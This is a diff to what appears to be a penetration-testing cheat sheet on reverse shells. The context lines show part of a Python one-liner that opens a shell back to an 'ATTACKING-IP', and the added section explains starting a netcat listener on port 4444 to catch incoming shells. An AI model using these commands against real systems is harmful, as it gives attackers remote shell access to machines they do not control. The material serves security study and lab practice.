@@ -18,3 +18,13 @@ python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SO
 ```
 
 Once again, replace the ATTACKING-IP and the port next to it to what you actually want to use for your IP and port. Also keep in mind, the distro might just call it python and not python3, depending on if they have other aliases installed.
+
+# Netcat Listening for Reverse Shells
+
+Now that we have gone over the server side of reverse shells, not its time to discuss the client side. In order to set up a listener for a reverse shell, use the following command (this is an example with my own port choice):
+
+```bash
+nc -nlvp 4444
+```
+
+This uses netcat to listen for incoming reverse shells on the port 4444, but you can use whatever port you like.
